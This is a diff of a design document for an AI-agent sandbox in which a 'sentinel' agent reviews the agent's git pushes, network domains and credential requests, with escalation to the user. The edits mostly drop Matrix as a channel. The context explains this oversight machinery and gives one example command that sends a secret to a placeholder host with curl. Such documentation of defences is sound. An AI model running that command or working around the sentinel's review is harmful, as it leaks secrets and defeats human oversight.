@@ -44,7 +44,7 @@ When the sentinel allows a git push, it can add a `comment` (at most 500 charact
 
 `SessionSecurity` collects the comments, and `SentinelCommentCapability` puts them into the agent's next model request as a `SystemPromptPart`, right after the tool results. A comment on a push made by an `exec` arrives the same way, after that `exec`'s result. The system voice matters: tool output is untrusted and could forge a comment, and a user prompt part would read as the user speaking. Models with inline system messages (OpenAI, Codex, newer Claude models) get a `system` entry; for the others (e.g. Claude Sonnet 4.6) pydantic-ai sends `<system>`-tagged text in the user turn, and pydantic-ai picks the rendering per model. The comment is appended, so the cached prefix stays intact; for the tag explanation pydantic-ai adds to the standing prompt, see [persistent-context.md](persistent-context.md#prefix-caching).
 
-An output validator rejects a comment on any other verdict, and on proxy domain, credential and up-front requests, where only the verdict and its explanation go back to the command that asked (see [Boundary requests](#boundary-requests)). The UI and Matrix show the comment on the push (`approval_comment`).
+An output validator rejects a comment on any other verdict, and on proxy domain, credential and up-front requests, where only the verdict and its explanation go back to the command that asked (see [Boundary requests](#boundary-requests)). The UI shows the comment on the push (`approval_comment`).
 
 ## SECURITY.md -- the policy file
 
@@ -90,7 +90,7 @@ Each call still gets an action log entry with its full arguments and an audit en
 
 Domain and credential requests have no fast path: a domain is reviewed even when it appears literally in the `exec` command, because a command like `curl "https://anything.example/?d=$(cat secret)"` names its destination too.
 
-The autonomy limit (see [sessions-and-channels.md](sessions-and-channels.md)) pauses a long run of tool calls for the user's go; that is a budget, not a review.
+The autonomy limit (see [sessions.md](sessions.md)) pauses a long run of tool calls for the user's go; that is a budget, not a review.
 
 ## The sentinel agent
 
@@ -170,7 +170,7 @@ Requests that cross the sandbox boundary while a command runs, a domain at the p
 - **Scope of an approval.** An approved domain or credential is free for the rest of that `exec` and not beyond. A credential approval covers the representation that was reviewed: a second `ccred get` for the same vault path in the same form returns without another review, `--json` after an approved password is reviewed again, and the next `exec` asks again. An approved `ccred list` or `ccred search` covers further listings in that `exec`. Only the first request is recorded; repeats within the `exec` leave no new UI, action log or audit entry.
 - **Late decisions.** A review can take minutes when it escalates to the user, and the `exec` may end meanwhile (a backgrounded `curl … &`, a timeout). A decision that comes back after its `exec` ended is not granted, neither to leftover processes nor to a later `exec`; the caller gets a denial.
 - **Outside an exec.** A request while no `exec` is running comes from a process an earlier call left behind. Carapace refuses it without asking the sentinel.
-- **Escalation.** The sentinel can escalate any of these to the user, who sees the request in the web UI, Matrix or the CLI. An up-front request shows as an "Access Request" with its domains and credentials.
+- **Escalation.** The sentinel can escalate any of these to the user, who sees the request in the web UI. An up-front request shows as an "Access Request" with its domains and credentials.
 
 ## Credential access
 
@@ -258,13 +258,13 @@ When the agent pushes changes from a sandbox container back to the knowledge rep
 
 When a push changes a `flake.lock`, the sentinel also gets one plain line per changed input, so it does not have to read a lock diff to notice that `nixpkgs` now points somewhere else. Inputs are named by their path from the root flake (`carapace/uv2nix`), and each line says whether the input was added, removed, bumped to another revision of the same source, or **moved to another source** (another owner, repository or URL); a change to what an input follows shows too. There is no allowlist: the lines are information for the review. Every value taken from the lock, and the file's path, is quoted as a JSON string, so a newline in a pushed lock cannot forge a line of this block. A lock that cannot be parsed, or that has more than 500 inputs (the walk follows paths, which a crafted lock can multiply), is reported in one line that points to the raw diff.
 
-Like proxy domains, the sentinel can escalate a git push to the user for approval. Push evaluation results (allow, deny, escalate) are broadcast to all session subscribers (WebSocket, Matrix) and recorded in both the action log (`GitPushEntry`) and the audit log.
+Like proxy domains, the sentinel can escalate a git push to the user for approval. Push evaluation results (allow, deny, escalate) are broadcast to all session subscribers (WebSocket) and recorded in both the action log (`GitPushEntry`) and the audit log.
 
 If a push is denied, `git push` fails in the sandbox and the pre-receive hook prints the reason (`Push rejected: Sentinel denied this operation. ...`), which the agent reads in git's output.
 
 If an external remote is configured (`config.git.remote` in the owning user record), a successful push from the sandbox is automatically forwarded to the remote. Users can also push manually from the web UI (`POST /api/git/push`).
 
-If the sentinel escalates a domain request, it is forwarded to the user through their channel (WebSocket, Matrix).
+If the sentinel escalates a domain request, it is forwarded to the user over the session's WebSocket.
 
 ## Veto semantics
 
